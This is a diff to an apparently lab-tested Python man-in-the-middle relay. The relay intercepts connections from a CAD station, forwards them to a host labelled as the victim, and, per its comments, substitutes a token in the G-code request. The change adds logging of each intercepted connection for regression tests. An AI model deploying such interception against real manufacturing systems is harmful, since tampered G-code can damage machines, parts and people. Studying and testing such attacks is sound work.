@@ -119,7 +119,9 @@ def main() -> int:
                 with contextlib.suppress(OSError):
                     s.shutdown(socket.SHUT_RDWR)
 
-    def obsluz(klient: socket.socket) -> None:
+    def obsluz(klient: socket.socket, adres: tuple[str, int]) -> None:
+        # Wiersz na każde przechwycone połączenie: testy regresji dowodzą po nim, że przekierowanie zadziałało.
+        print(f"[podmiana] przechwycono połączenie od {adres[0]}:{adres[1]} do {args.ofiara_b}:{args.port}", flush=True)
         serwer = socket.create_connection((args.ofiara_b, args.port), timeout=5)
         # Pierwszy blok od stacji CAD: nagłówki + ciało G-code. Podmieniamy token i poprawiamy Content-Length.
         bufor = b""
@@ -180,8 +182,8 @@ def main() -> int:
     )
     try:
         while True:
-            klient, _ = nasluch.accept()
-            threading.Thread(target=obsluz, args=(klient,), daemon=True).start()
+            klient, adres = nasluch.accept()
+            threading.Thread(target=obsluz, args=(klient, adres), daemon=True).start()
     except OSError:
         pass
     return 0
